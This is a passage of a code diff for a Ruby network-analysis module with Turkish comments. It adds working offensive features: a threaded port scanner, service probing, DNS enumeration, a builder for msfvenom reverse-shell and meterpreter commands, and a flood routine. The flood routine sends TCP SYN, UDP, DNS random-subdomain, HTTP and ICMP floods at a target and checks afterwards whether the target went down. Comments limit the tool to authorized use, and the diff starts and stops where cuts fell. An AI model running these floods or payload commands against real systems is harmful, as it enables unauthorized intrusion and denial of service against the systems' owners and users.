+        system("#{path} stop > NUL 2>&1") if path
+      end
+      thread.join(2) rescue nil
+
+      add_network_event('capture_stopped', 'Packet capture stopped')
+      broadcast('capture_stopped', { backend: backend, pid: pid })
+      { status: 'stopped' }
     end
 
     def self.process_packet(pkt)
@@ -650,13 +1773,14 @@ module NetworkAnalyzer
         
         [pkt[:src_ip], pkt[:dst_ip]].each do |ip|
           next unless ip
-          STATE[:device_usage][ip] ||= { in: 0, out: 0, packets: 0 }
+          STATE[:device_usage][ip] ||= { in: 0, out: 0, packets: 0, last_seen: nil }
           if ip == pkt[:src_ip]
             STATE[:device_usage][ip][:out] += pkt[:length]
           else
             STATE[:device_usage][ip][:in] += pkt[:length]
           end
           STATE[:device_usage][ip][:packets] += 1
+          STATE[:device_usage][ip][:last_seen] = Time.now.to_s
         end
         STATE[:packets_total] += 1
       end
@@ -667,66 +1791,143 @@ module NetworkAnalyzer
     # METASPLOIT-STYLE MODULES
     # ==========================================
     
-    def self.scan_vulnerabilities(target_ip, ports = nil)
-      results = { target: target_ip, vulnerabilities: [], scan_time: Time.now.to_s }
-      
-      ports ||= [21, 22, 23, 25, 53, 80, 110, 143, 443, 445, 3306, 3389, 5432, 8080, 8443]
-      
-      ports.each do |port|
-        begin
-          Timeout.timeout(2) { TCPSocket.new(target_ip, port).close }
-          
-          # Servis banner'ı al
-          banner = self.class.grab_banner(target_ip, port)
-          
-          # Basit vulnerability check
-          vulns = check_service_vulns(port, banner)
-          
-          results[:vulnerabilities] << {
-            port:            port,
-            service:         self.class.guess_service(port),
-            banner:          banner,
-            vulnerabilities: vulns,
-            severity:        vulns.empty? ? 'info' : 'high'
-          } unless vulns.empty?
-          
-        rescue
-          next
+    def self.scan_vulnerabilities(target_ip, ports = nil, task_id = nil)
+      cancel = lambda { task_id ? scan_cancelled?(task_id) : false }
+
+      on_progress = lambda do |p|
+        next unless task_id
+        STATE_MUTEX.synchronize do
+          st = STATE[:active_scans][task_id]
+          if st
+            st[:stage] = p[:stage]
+            st[:progress] = p[:progress]
+          end
+          STATE[:vuln_results][task_id] ||= { target: target_ip, status: 'running' }
+          STATE[:vuln_results][task_id][:stage] = p[:stage]
+          STATE[:vuln_results][task_id][:progress] = p[:progress]
         end
+        broadcast('vuln_progress', p)
       end
-      
+
+      on_finding = lambda do |f|
+        next unless task_id
+        broadcast('vuln_finding', { task_id: task_id, target: target_ip, finding: f[:finding] })
+      end
+
+      results = NetworkAnalyzer::VulnScanner.scan(
+        target_ip,
+        ports: ports,
+        task_id: task_id,
+        cancelled: cancel,
+        on_progress: on_progress,
+        on_finding: on_finding
+      )
+
+      # CVE korelasyonu: yalnızca gerçek NVD akışı yüklenmişse çalışır.
+      if defined?(NetworkAnalyzer::CveEngine) && NetworkAnalyzer::CveEngine.available?
+        cve_matches = []
+        (results[:services] || []).each do |svc|
+          next if svc[:version].to_s.empty?
+          NetworkAnalyzer::CveEngine.match(product: svc[:service], version: svc[:version]).each do |c|
+            next unless c[:cve_id]
+            entry = {
+              port: svc[:port], service: svc[:service], cve_id: c[:cve_id],
+              cvss_score: c[:cvss_score], cvss_vector: c[:cvss_vector], severity: c[:severity],
+              title: "CVE eşleşmesi: #{c[:cve_id]} (#{svc[:service]} #{svc[:version]})",
+              evidence: c[:evidence], description: c[:description],
+              verification: 'version_range_only', verified: false,
+              note: 'Sürüm aralığı eşleşmesi; yamalı olabilir.'
+            }
+            cve_matches << entry
+            results[:vulnerabilities] << entry
+            results[:findings] << entry
+          end
+        end
+        results[:cve_matches] = cve_matches
+        results[:cve_source] = 'offline_nvd_feed'
+        counts = { 'critical' => 0, 'high' => 0, 'medium' => 0, 'low' => 0, 'info' => 0 }
+        results[:vulnerabilities].each do |f|
+          sev = (f[:severity] || 'info').to_s.downcase
+          counts[sev] = (counts[sev] || 0) + 1
+        end
+        results[:summary] = counts.merge(total: results[:vulnerabilities].length)
+      else
+        results[:cve_matches] = []
+        results[:cve_source] = 'unavailable_no_feed'
+      end
+
+      if task_id
+        STATE_MUTEX.synchronize { STATE[:vuln_results][task_id] = results }
+      end
       STATE_MUTEX.synchronize { STATE[:vulnerabilities] << results }
-      
-      add_network_event('vuln_scan_complete', "Vulnerability scan completed: #{target_ip} - #{results[:vulnerabilities].length} vulns found")
+
+      unless results[:status] == 'cancelled'
+        add_network_event(
+          'vuln_scan_complete',
+          "Vulnerability scan completed: #{target_ip} - #{results[:vulnerabilities].length} bulgu",
+          { task_id: task_id, score: results.dig(:summary, :score) }
+        )
+      end
       results
     end
 
     def self.grab_banner(ip, port)
+      sock = nil
+      ssl = nil
       begin
-        Timeout.timeout(3) do
-          if [443, 8443].include?(port)
-            # SSL bağlantısı
-            tcp  = TCPSocket.new(ip, port)
-            ctx  = OpenSSL::SSL::SSLContext.new
-            ctx.verify_mode = OpenSSL::SSL::VERIFY_NONE
-            ssl  = OpenSSL::SSL::SSLSocket.new(tcp, ctx)
-            ssl.connect
-            ssl.write("HEAD / HTTP/1.0\r\nHost: #{ip}\r\n\r\n")
-            banner = ssl.read(1024).to_s.strip
-            ssl.close rescue nil
-            tcp.close rescue nil
-            banner[0..200]
-          else
-            sock = TCPSocket.new(ip, port)
-            sock.write("HEAD / HTTP/1.0\r\n\r\n") if [80, 8080].include?(port)
-            sock.write("VERSION\r\n")              if [21, 25].include?(port)
-            banner = sock.read(1024).to_s.strip
-            sock.close
-            banner[0..200]
-          end
+        if [443, 8443].include?(port)
+          tcp = Socket.tcp(ip, port, connect_timeout: 1)
+          ctx = OpenSSL::SSL::SSLContext.new
+          ctx.verify_mode = OpenSSL::SSL::VERIFY_NONE
+          ssl = OpenSSL::SSL::SSLSocket.new(tcp, ctx)
+          ssl.connect
+          ssl.write("HEAD / HTTP/1.0\r\nHost: #{ip}\r\n\r\n")
+          banner = Timeout.timeout(1) { ssl.readpartial(1024) }.to_s.strip
+          banner[0..200]
+        else
+          sock = Socket.tcp(ip, port, connect_timeout: 1)
+          sock.write("HEAD / HTTP/1.0\r\n\r\n") if [80, 8080].include?(port)
+          sock.write("VERSION\r\n") if [21, 25].include?(port)
+          ready = IO.select([sock], nil, nil, 0.3)
+          ready ? sock.read_nonblock(1024).to_s.strip[0..200] : ''
         end
       rescue
         nil
+      ensure
+        ssl.close rescue nil
+        sock.close rescue nil
+      end
+    end
+
+    # Gerçek TLS el sıkışmasından sürüm/cipher/sertifika bilgisi.
+    # Zincir doğrulaması yapılmadığı için bunu açıkça raporluyoruz.
+    def self.tls_probe(host, port)
+      sock = nil
+      ssl  = nil
+      begin
+        sock = Socket.tcp(host, port, connect_timeout: 3)
+        ctx  = OpenSSL::SSL::SSLContext.new
+        ctx.verify_mode = OpenSSL::SSL::VERIFY_NONE
+        ssl  = OpenSSL::SSL::SSLSocket.new(sock, ctx)
+        ssl.hostname = host
+        Timeout.timeout(5) { ssl.connect }
+        cert = ssl.peer_cert
+        now  = Time.now
+        {
+          tls_version: ssl.ssl_version,
+          cipher: (ssl.cipher ? ssl.cipher[0] : nil),
+          cert_subject: cert ? safe_text(cert.subject.to_s, 200) : nil,
+          cert_issuer: cert ? safe_text(cert.issuer.to_s, 200) : nil,
+          cert_time_valid: cert ? (cert.not_before <= now && now <= cert.not_after) : nil,
+          cert_not_after: (cert&.not_after&.iso8601),
+          cert_chain_verified: false,
+          note: 'Sertifika zinciri doğrulanmadı; yalnızca görüşülen TLS sürümü ve sertifika alanları gerçektir.'
+        }
+      rescue => e
+        { tls_version: nil, cert_chain_verified: false, error: safe_text(e.message, 200) }
+      ensure
+        ssl&.close rescue nil
+        sock&.close rescue nil
       end
     end
 
@@ -755,88 +1956,313 @@ module NetworkAnalyzer
       vulns
     end
 
+    PAYLOAD_MODULES = {
+      'reverse_tcp' => 'windows/shell/reverse_tcp',
+      'bind_tcp'    => 'windows/shell/bind_tcp',
+      'meterpreter' => 'windows/x64/meterpreter/reverse_tcp'
+    }.freeze
+
+    # Bu bölüm dosya/shellcode ÜRETMEZ. Yalnızca yetkili ortamda çalıştırılacak
+    # gerçek msfvenom komutunu döndürür. Sahte bayt dizileri kaldırıldı.
     def self.generate_payload(payload_type, options = {})
-      payloads = {
-        reverse_tcp: {
-          name: 'Reverse TCP Shell',
-          description: 'Connects back to attacker',
-          platform: 'multi',
-          arch: 'x86',
-          payload: generate_shellcode('reverse_tcp', options[:lhost], options[:lport])
-        },
-        bind_tcp: {
-          name: 'Bind TCP Shell',
-          description: 'Listens for connection',
-          platform: 'multi',
-          arch: 'x86',
-          payload: generate_shellcode('bind_tcp', nil, options[:lport])
-        },
-        meterpreter: {
-          name: 'Meterpreter Reverse TCP',
-          description: 'Advanced payload with stdapi',
-          platform: 'windows',
-          arch: 'x64',
-          payload: '[METASPLOIT PAYLOAD PLACEHOLDER]'
-        }
+      type = safe_text(payload_type, 40)
+      mod  = PAYLOAD_MODULES[type] || PAYLOAD_MODULES['reverse_tcp']
+      lhost = safe_text((options[:lhost] || options['lhost']).to_s, 100).strip
+      lhost = '127.0.0.1' if lhost.empty?
+      lport = (options[:lport] || options['lport'] || 4444).to_i
+      lport = 4444 unless lport.between?(1, 65_535)
+
+      cmd = if type == 'bind_tcp'
+              "msfvenom -p #{mod} LPORT=#{lport} -f exe"
+            else
+              "msfvenom -p #{mod} LHOST=#{lhost} LPORT=#{lport} -f exe"
+            end
+
+      result = {
+        mode: 'command_only', type: type, payload: mod, command: cmd,
+        artifact: nil, generated: false,
+        note: 'Bu bölüm yalnızca gerçek msfvenom komutunu üretir; dosya oluşturmaz, indirmez veya çalıştırmaz. Yetkili ortamda msfvenom ile çalıştırın.'
       }
-      
-      result = payloads[payload_type.to_sym] || payloads[:reverse_tcp]
       STATE_MUTEX.synchronize { STATE[:payloads] << result }
       result
     end
 
-    def self.generate_shellcode(type, host, port)
-      # Simulated shellcode generation
-      port ||= 4444
-      host ||= '127.0.0.1'
-      "\\x90\\x90\\x90 [Shellcode for #{type} to #{host}:#{port}] \\xcc"
-    end
-
     def self.run_auxiliary(module_name, target, options = {})
-      results = { module: module_name, target: target, status: 'running', data: [] }
-      
+      task_id = options[:task_id]
+      started = Time.now.to_f
+      results = {
+        module: module_name, target: target, task_id: task_id,
+        status: 'running', data: [], start_time: started
+      }
+
+      if task_id && scan_cancelled?(task_id)
+        return results.merge(status: 'cancelled', end_time: Time.now.to_f, duration: 0.0)
+      end
+
       case module_name.to_sym
       when :scanner_port
-        results[:data] = port_scan(target, options[:ports] || (1..1000).to_a)
+        results[:data] = port_scan(target, options[:ports] || (1..1000), task_id, options[:threads])
       when :scanner_smb
         results[:data] = smb_scan(target)
       when :scanner_ssh
         results[:data] = ssh_enum(target)
       when :dos_synflood
-        results[:data] = syn_flood(target, options[:port] || 80, options[:duration] || 10)
+        results[:data] = syn_flood(target, options[:port] || 80, options[:duration] || 10, task_id)
       when :gather_dns
         results[:data] = dns_enum(target)
+      else
+        results[:data] = [{ error: safe_text("Unknown module: #{module_name}", 200) }]
       end
-      
-      results[:status] = 'completed'
-      STATE_MUTEX.synchronize { STATE[:auxiliary_results][module_name] = results }
+
+      results[:status] = (task_id && scan_cancelled?(task_id)) ? 'cancelled' : 'completed'
+      results[:end_time] = Time.now.to_f
+      results[:duration] = (results[:end_time] - started).round(3)
+      STATE_MUTEX.synchronize do
+        STATE[:auxiliary_results][module_name.to_sym] = results
+        STATE[:auxiliary_results][task_id.to_s] = results if task_id
+      end
       results
     end
 
-    def self.port_scan(target, ports)
-      open_ports = []
-      ports.each do |port|
-        begin
-          Timeout.timeout(0.5) { TCPSocket.new(target, port).close }
-          open_ports << { port: port, service: guess_service(port) }
-        rescue
+    # "22,80,443", "1-1024", [22, 80] veya 1..1024 biçimlerini kabul et
+    def self.parse_ports(value, fallback = (1..1000))
+      raw = value.nil? || value.to_s.strip.empty? ? fallback : value
+      parts = case raw
+              when Range then [raw]
+              when Array then raw.flat_map { |v| v.is_a?(Range) ? [v] : v.to_s.split(',') }
+              else raw.to_s.split(',')
+              end
+
+      list = []
+      parts.each do |part|
+        if part.is_a?(Range)
+          a = [part.begin.to_i, 1].max
+          b = [part.end.to_i, 65535].min
+          list.concat((a..b).to_a) if a <= b
+          next
+        end
+        s = part.to_s.strip
+        next if s.empty?
+        if (m = s.match(/\A(\d+)\s*-\s*(\d+)\z/))
+          a = m[1].to_i
+          b = m[2].to_i
+          a, b = b, a if a > b
+          a = [a, 1].max
+          b = [b, 65535].min
+          list.concat((a..b).to_a) if a <= b
+        elsif s.match?(/\A\d+\z/)
+          p = s.to_i
+          list << p if p.between?(1, 65_535)
         end
       end
-      open_ports
+      list = fallback.to_a if list.empty?
+      list.map(&:to_i).select { |p| p.between?(1, 65_535) }.uniq.sort
+    end
+
+    def self.port_scan(target, ports, task_id = nil, threads = 40)
+      threads = 40 if threads.nil?
+      ports = parse_ports(ports)
+      open_ports = []
+      queue = Queue.new
+      ports.each { |p| queue << p }
+
+      scanned = 0
+      mutex = Mutex.new
+      workers = [[[threads.to_i, 1].max, 100].min, ports.length].min
+
+      worker_threads = workers.times.map do
+        Thread.new do
+          loop do
+            break if task_id && scan_cancelled?(task_id)
+            port = begin
+              queue.pop(true)
+            rescue ThreadError
+              break
+            end
+
+            begin
+              Socket.tcp(target, port, connect_timeout: 0.3) { |sock| sock.close }
+              found = { port: port, service: guess_service(port) }
+              mutex.synchronize { open_ports << found }
+              broadcast('aux_port_found', { task_id: task_id, target: target, port: port, service: found[:service] })
+            rescue
+              # kapalı/filtrelenmiş
+            ensure
+              n = mutex.synchronize { scanned += 1 }
+              if task_id
+                pct = ports.empty? ? 100 : (n.to_f / ports.length * 100).round
+                st = STATE_MUTEX.synchronize do
+                  entry = STATE[:active_scans][task_id]
+                  entry[:scanned] = n if entry
+                  entry
+                end
+                if st && (n % 5 == 0 || n == ports.length)
+                  broadcast('aux_progress', {
+                    task_id: task_id, target: target, scanned: n,
+                    total: ports.length, progress: pct, current_port: port
+                  })
+                end
+              end
+            end
+          end
+        end
+      end
+      worker_threads.each(&:join)
+
+      open_ports.sort_by { |r| r[:port] }
+    end
+
+    # İptal edilebilir async port taraması
+    def self.portscan_scan(target, ports)
+      scan_id = SecureRandom.hex(8)
+      results = {
+        target: target, ports: [], open_ports: [], duration: 0,
+        status: 'running', start_time: Time.now.to_s, total: ports.length
+      }
+      STATE_MUTEX.synchronize do
+        STATE[:portscan_results][scan_id] = results
+        STATE[:active_scans][scan_id] = { status: 'running', tool: 'portscan', target: target, scanned: 0 }
+      end
+
+      Thread.new do
+        start = Time.now
+        ports.each do |port|
+          cancelled = STATE_MUTEX.synchronize { STATE[:active_scans].dig(scan_id, :cancel) }
+          break if cancelled
+
+          begin
+            Socket.tcp(target, port, connect_timeout: 0.5) { |sock| sock.close }
+            service = guess_service(port)
+            STATE_MUTEX.synchronize do
+              results[:ports] << { port: port, status: 'open', service: service }
+              results[:open_ports] << { port: port, service: service }
+            end
+            broadcast('portscan_port_found', { scan_id: scan_id, port: port, service: service })
+          rescue Timeout::Error
+            STATE_MUTEX.synchronize { results[:ports] << { port: port, status: 'filtered' } }
+          rescue
+            STATE_MUTEX.synchronize { results[:ports] << { port: port, status: 'closed' } }
+          ensure
+            n = STATE_MUTEX.synchronize do
+              st = STATE[:active_scans][scan_id]
+              st ? st[:scanned] = (st[:scanned] || 0) + 1 : nil
+            end
+            if n
+              pct = ports.empty? ? 100 : (n.to_f / ports.length * 100).round
+              broadcast('portscan_progress', {
+                scan_id: scan_id, scanned: n, total: ports.length,
+                progress: pct, current_port: port
+              })
+            end
+          end
+        end
+
+        cancelled = STATE_MUTEX.synchronize do
+          st = STATE[:active_scans][scan_id]
+          st ? (st[:cancel] || st[:status] == 'cancelled') : false
+        end
+        results[:status] = cancelled ? 'cancelled' : 'completed'
+        results[:duration] = (Time.now - start).round(2)
+        STATE_MUTEX.synchronize { STATE[:active_scans].delete(scan_id) }
+        broadcast('portscan_complete', { scan_id: scan_id, results: results })
+        broadcast('task_done', { task_id: scan_id })
+      end
+
+      scan_id
+    end
+
+    def self.cancel_portscan(scan_id)
+      ok = STATE_MUTEX.synchronize do
+        st = STATE[:active_scans][scan_id]
+        if st && st[:tool] == 'portscan'
+          st[:cancel] = true
+          st[:status] = 'cancelling'
+          true
+        else
+          false
+        end
+      end
+      broadcast('portscan_cancelled', { scan_id: scan_id }) if ok
+      ok
+    end
+
+    # OS kaynaklı hata/banner metinlerini JSON için güvenli UTF-8'e çevir.
+    # Geçerli Türkçe UTF-8 korunur; bozuk IBM857/Windows-1254 metinleri dönüştürülür.
+    def self.safe_text(value, max = 300)
+      raw = value.to_s.dup
+      s = raw
+
+      unless raw.encoding == Encoding::UTF_8 && raw.valid_encoding?
+        converted = nil
+        ['Windows-1254', 'IBM857', 'ISO-8859-9'].each do |enc|
+          begin
+            candidate = raw.dup.force_encoding(Encoding.find(enc))
+            next unless candidate.valid_encoding?
+            candidate = candidate.encode(Encoding::UTF_8)
+            if candidate.valid_encoding?
+              converted = candidate
+              break
+            end
+          rescue
+          end
+        end
+        s = converted || raw.dup.force_encoding(Encoding::UTF_8).scrub('?')
+      end
+
+      s = s.to_s.gsub(/[\x00-\x08\x0B\x0C\x0E-\x1F]/, ' ')
+      s[0, max].to_s
+    rescue
+      raw.to_s.force_encoding(Encoding::UTF_8).scrub('?')[0, max].to_s
+    end
+
+    # Basit TCP probe — platformlar arası güvenli (Socket.tcp connect_timeout)
+    def self.probe_tcp(ip, port, payload = nil, timeout = 0.7)
+      sock = nil
+      begin
+        sock = Socket.tcp(ip, port, connect_timeout: timeout)
+        sock.write(payload) if payload
+        ready = IO.select([sock], nil, nil, timeout)
+        banner = ready ? sock.read_nonblock(2048).to_s.strip : ''
+        { state: 'open', banner: safe_text(banner, 300) }
+      rescue Errno::ECONNREFUSED, Errno::ETIMEDOUT, SocketError, IOError
+        { state: 'closed', banner: '' }
+      rescue => e
+        { state: 'filtered', banner: safe_text(e.message, 120) }
+      ensure
+        sock.close rescue nil
+      end
     end
 
     def self.smb_scan(target)
-      [{ share: 'IPC$', access: 'readonly', info: 'Default share' }]
+      [139, 445].map do |port|
+        probe = probe_tcp(target, port, nil, 0.7)
+        {
+          port: port,
+          service: 'SMB/NetBIOS',
+          state: probe[:state],
+          banner: probe[:banner],
+          note: probe[:state] == 'open' ? 'Port açık; paylaşım/oturum ayrıca doğrulanmalı' : 'Erişilemedi'
+        }
+      end
     end
 
     def self.ssh_enum(target)
-      [{ user: 'root', auth: 'password', valid: false }]
+      probe = probe_tcp(target, 22, nil, 0.8)
+      version = probe[:banner][/SSH-\d+(?:\.\d+)?-[^\s\r\n]+/, 0]
+      [{
+        port: 22,
+        service: 'SSH',
+        state: probe[:state],
+        version: version,
+        banner: probe[:banner],
+        note: version ? 'Banner alındı' : (probe[:state] == 'open' ? 'Banner alınamadı' : 'Erişilemedi')
+      }]
     end
 
-    def self.syn_flood(target, port, duration)
+    def self.syn_flood(target, port, duration, task_id = nil)
       count = 0
       start = Time.now
-      while Time.now - start < duration
+      while Time.now - start < duration && !(task_id && scan_cancelled?(task_id))
         begin
           sock = Socket.new(Socket::AF_INET, Socket::SOCK_STREAM, 0)
           begin
@@ -858,93 +2284,628 @@ module NetworkAnalyzer
       { packets_sent: count, duration: duration }
     end
 
+    # İptal edilebilir, gerçek sayaçlı flood testi
+    def self.run_flood(target, type, duration, intensity, port, job_id = nil, dns_domain: nil)
+      started  = Time.now.to_f
+      run_started = started
+      type     = safe_text(type || 'tcp_syn', 40)
+      target   = safe_text(target, 200)
+      port     = port.to_i
+      port     = 80 unless port.between?(1, 65_535)
+      duration = [[duration.to_i, 1].max, 300].min
+      intensity = [[intensity.to_i, 1].max, 10_000].min
+
+      results = {
+        job_id: job_id, task_id: job_id, target: target, type: type,
+        status: 'running', packets_sent: 0, req_per_sec: 0,
+        duration: duration, intensity: intensity, port: port,
+        dns_domain: dns_domain.to_s.strip, start_time: started,
+        simulated: false
+      }
+
+      cancelled = -> { job_id && scan_cancelled?(job_id) }
+      remote_ip = begin
+        Resolv.getaddress(target)
+      rescue
+        target
+      end
+
+      Thread.new do
+        begin
+          baseline = ping_host(target, 1)
+          base_stats = ping_stats(target, 2)
+          results[:target_reachable_before] = baseline
+          results[:latency_ms] = base_stats[:latency_ms]
+          results[:packet_loss_pct] = base_stats[:loss_pct]
+
+          unless cancelled.call
+            sent = 0
+            last_report = 0.0
+            run_started = Time.now.to_f
+            results[:run_started] = run_started
+            deadline = run_started + duration
+            udp_sock = nil
+
+            begin
+              case type
+              when 'tcp_syn'
+                while Time.now.to_f < deadline && !cancelled.call
+                  begin
+                    sock = Socket.new(Socket::AF_INET, Socket::SOCK_STREAM, 0)
+                    begin
+                      sock.connect_nonblock(Socket.pack_sockaddr_in(port, remote_ip))
+                    rescue Errno::EINPROGRESS, Errno::EWOULDBLOCK, Errno::EALREADY, IO::WaitWritable
+                      # bağlantı sürüyor
+                    rescue Errno::ECONNREFUSED, Errno::ETIMEDOUT, Errno::ENETUNREACH
+                      # kapalı / filtrelenmiş
+                    end
+                    sent += 1
+                  rescue
+                    # socket hatası sayacı bozmaz
+                  ensure
+                    sock.close rescue nil
+                  end
+                  sent, last_report = report_flood(results, job_id, type, sent, deadline, run_started, last_report, intensity)
+                  flood_pause(1.0 / intensity, cancelled)
+                end
+
+              when 'udp'
+                udp_sock = UDPSocket.new
+                data = 'X' * 1024
+                while Time.now.to_f < deadline && !cancelled.call
+                  begin
+                    udp_sock.send(data, 0, remote_ip, port)
+                    sent += 1
+                  rescue
+                    # gönderim hatası
+                  end
+                  sent, last_report = report_flood(results, job_id, type, sent, deadline, run_started, last_report, intensity)
+                  flood_pause(1.0 / intensity, cancelled)
+                end
+
+              when 'dns_flood'
+                domain = dns_domain.to_s.strip.downcase.sub(/\.\z/, '')
+                unless domain =~ /\A[a-z0-9.-]+\.[a-z]{2,}\z/
+                  results[:error] = 'dns_domain_required'
+                else
+                  udp_sock = UDPSocket.new
+                  results[:dns_domain] = domain
+                  while Time.now.to_f < deadline && !cancelled.call
+                    begin
+                      qname = "#{SecureRandom.hex(4)}.#{domain}"
+                      packet = build_dns_query(qname, SecureRandom.random_number(65_535))
+                      udp_sock.send(packet, 0, remote_ip, port)
+                      sent += 1
+                    rescue
+                      # gönderim hatası: sayaç artırılmaz
+                    end
+                    sent, last_report = report_flood(results, job_id, type, sent, deadline, run_started, last_report, intensity)
+                    flood_pause(1.0 / intensity, cancelled)
+                  end
+                end
+
+              when 'http'
+                path = '/'
+                while Time.now.to_f < deadline && !cancelled.call
+                  sent += 1
+                  begin
+                    s = Socket.tcp(remote_ip, port, connect_timeout: 0.15)
+                    s.write("GET #{path} HTTP/1.0\r\nHost: #{target}\r\nConnection: close\r\n\r\n")
+                    response = begin
+                      Timeout.timeout(0.3) { s.read(256) }
+                    rescue
+                      nil
+                    end
+                    unless response.nil? || response.empty?
+                      results[:responses_received] = (results[:responses_received] || 0) + 1
+                    end
+                  rescue
+                    # bağlantı/yanıt hatası
+                  ensure
+                    s.close rescue nil
+                  end
+                  sent, last_report = report_flood(results, job_id, type, sent, deadline, run_started, last_report, intensity)
+                  flood_pause(1.0 / intensity, cancelled)
+                end
+
+              when 'icmp', 'ping_flood'
+                # ICMP sistem pingi ile gönderilir; süreç patlamasını önlemek için en fazla 50/sn
+                cmd = if NetworkAnalyzer::Portable.windows?
+                        "ping -n 1 -w 300 #{target} > NUL 2>&1"
+                      else
+                        "ping -c 1 -W 1 #{target} > /dev/null 2>&1"
+                      end
+                interval = [1.0 / intensity, 0.02].max
+                while Time.now.to_f < deadline && !cancelled.call
+                  system(cmd)
+                  sent += 1
+                  sent, last_report = report_flood(results, job_id, type, sent, deadline, run_started, last_report, intensity)
+                  flood_pause(interval, cancelled)
+                end
+
+              else
+                results[:error] = "Unknown flood type: #{type}"
+              end
+            ensure
+              udp_sock.close rescue nil
+            end
+
+            report_flood(results, job_id, type, sent, deadline, run_started, last_report, intensity)
+          end
+
+          if cancelled.call
+            results[:status] = 'cancelled'
+          elsif results[:error]
+            results[:status] = 'error'
+          else
+            results[:status] = 'completed'
+            after = ping_host(target, 1)
+            after_stats = ping_stats(target, 2)
+            results[:target_survived] = after
+            results[:target_alive_after] = after
+            results[:target_dropped] = !!(baseline && !after)
+            results[:latency_after_ms] = after_stats[:latency_ms]
+            results[:packet_loss_after_pct] = after_stats[:loss_pct]
+          end
+        rescue => e
+          results[:status] = cancelled.call ? 'cancelled' : 'error'
+          results[:error] = safe_text(e.message, 200)
+        ensure
+          results[:end_time] = Time.now.to_f
+          results[:duration_actual] = (results[:end_time] - run_started).round(3)
+          elapsed = results[:end_time] - run_started
+          results[:req_per_sec] = elapsed.positive? ? (results[:packets_sent] / elapsed).round : 0
+          STATE_MUTEX.synchronize do
+            STATE[:flood_tests][job_id.to_s] = results if job_id
+            STATE[:flood_tests][target] = results
+            STATE[:active_scans].delete(job_id) if job_id
+          end
+          if results[:status] == 'cancelled'
+            broadcast('flood_cancelled', results)
+          else
+            broadcast('flood_complete', results)
+          end
+          broadcast('task_done', { task_id: job_id }) if job_id
+        end
+      end
+
+      results
+    end
+
+    # Gerçek DNS A sorgusu paketi (RFC 1035). Yanıt okunmaz; yalnızca gönderilen
+    # gerçek UDP paketi sayılır.
+    def self.build_dns_query(domain, transaction_id)
+      labels = domain.to_s.split('.').reject(&:empty?).map do |label|
+        [label.bytesize].pack('C') + label
+      end.join + "\x00"
+      [transaction_id.to_i & 0xffff, 0x0100, 1, 0, 0, 0].pack('n6') +
+        labels + [1, 1].pack('n2')
+    end
+
+    def self.report_flood(results, job_id, type, sent, deadline, run_started, last_report, intensity)
+      results[:packets_sent] = sent
+      now = Time.now.to_f
+      if now - last_report >= 0.25 || now >= deadline
+        elapsed = now - run_started
+        pct = results[:duration].to_f.zero? ? 100 : [(elapsed / results[:duration] * 100).round, 100].min
+        broadcast('flood_progress', {
+          job_id: job_id, task_id: job_id, target: results[:target], type: type,
+          sent: sent, elapsed: elapsed.round(2), duration: results[:duration],
+          progress: pct, rate: elapsed.positive? ? (sent / elapsed).round : 0
+        })
+        rate = elapsed.positive? ? (sent / elapsed).round : 0
+        results[:req_per_sec] = rate
+        last_report = now
+      end
+      [sent, last_report]
+    end
+
+    def self.flood_pause(seconds, cancelled)
+      sec = seconds.to_f
+      return if sec <= 0
+      if sec <= 0.05
+        sleep sec
+      else
+        (sec / 0.05).floor.times do
+          break if cancelled.call
+          sleep 0.05
+        end
+      end
+    end
+
+    # Sistem DNS sunucusunu platforma göre bul (Resolv varsayılanı 0.0.0.0 olabiliyor)
+    def self.dns_nameserver
+      path = nil
+      begin
+        if NetworkAnalyzer::Portable.platform == :windows
+          ps = <<~PS
+            $servers = Get-DnsClientServerAddress -AddressFamily IPv4 -ErrorAction SilentlyContinue | Where-Object { $_.ServerAddresses.Count -gt 0 }
+            if ($servers) { $servers[0].ServerAddresses[0] }
+          PS
+          path = File.join(Dir.tmpdir, "netanalyzer_dns_#{Process.pid}.ps1")
+          File.write(path, ps)
+          out = `powershell -NoProfile -ExecutionPolicy Bypass -File "#{path.tr('\\', '/')}" 2>nul`.to_s
+          out.lines.map(&:strip).find { |line| line =~ /^\d+\.\d+\.\d+\.\d+$/ }
+        else
+          File.readlines('/etc/resolv.conf').map { |line| line[/nameserver\s+([\d.]+)/, 1] }.compact.first
+        end
+      rescue
+        nil
+      ensure
+        File.delete(path) rescue nil
+      end
+    end
+
     def self.dns_enum(target)
-      Resolv.getaddresses(target).map { |ip| { type: 'A', value: ip } }
+      target = safe_text(target, 200).strip
+      records = []
+      is_ip = begin
+        IPAddr.new(target)
+        true
+      rescue
+        false
+      end
+
+      # 1) Sistem çözümleyicisi (en güvenilir kaynak)
+      if is_ip
+        begin
+          name = Resolv.getname(target).to_s
+          records << { type: 'PTR', value: name } unless name.empty? || name == target
+        rescue
+          records << { type: 'PTR', value: 'reverse lookup failed' }
+        end
+        records << { type: 'IP', value: target }
+      else
+        begin
+          Resolv.getaddresses(target).each do |addr|
+            type = addr.to_s.include?(':') ? 'AAAA' : 'A'
+            records << { type: type, value: safe_text(addr, 80) }
+          end
+        rescue
+          # aşağıda DNS sunucusu ile tekrar denenir
+        end
+      end
+
+      # 2) Ek kayıtlar (MX/NS/TXT/CNAME) — gerçek nameserver ile
+      ns = dns_nameserver
+      if ns
+        dns = nil
+        begin
+          dns = Resolv::DNS.new(nameserver: [ns], timeout: 2)
+          types = if is_ip
+                    { 'PTR' => Resolv::DNS::Resource::IN::PTR }
+                  else
+                    {
+                      'A'     => Resolv::DNS::Resource::IN::A,
+                      'AAAA'  => Resolv::DNS::Resource::IN::AAAA,
+                      'MX'    => Resolv::DNS::Resource::IN::MX,
+                      'NS'    => Resolv::DNS::Resource::IN::NS,
+                      'TXT'   => Resolv::DNS::Resource::IN::TXT,
+                      'CNAME' => Resolv::DNS::Resource::IN::CNAME
+                    }
+                  end
+          types.each do |label, klass|
+            dns.getresources(target, klass).each do |rr|
+              value = case label
+                      when 'A', 'AAAA' then rr.address.to_s
+                      when 'MX'        then rr.exchange.to_s
+                      when 'NS', 'CNAME', 'PTR' then rr.name.to_s
+                      when 'TXT'       then rr.strings.join
+                      end
+              records << { type: label, value: safe_text(value, 200) }
+            end
+          end
+        rescue
+          records << { type: 'note', value: 'Ek DNS kayıtları sorgulanamadı; sistem çözümleyicisi sonuçları kullanıldı' } if records.empty?
+        ensure
+          dns.close rescue nil
+        end
+      end
+
+      records << { type: 'note', value: 'Kayıt bulunamadı' } if records.empty?
+      records.uniq
     end
 
     # ==========================================
     # EXPLOIT & FLOOD
     # ==========================================
     
-    def self.send_exploit_payload(target_ip, payload_type, options = {})
-      results = { target: target_ip, type: payload_type, status: 'initiated', logs: [], start_time: Time.now.to_f }
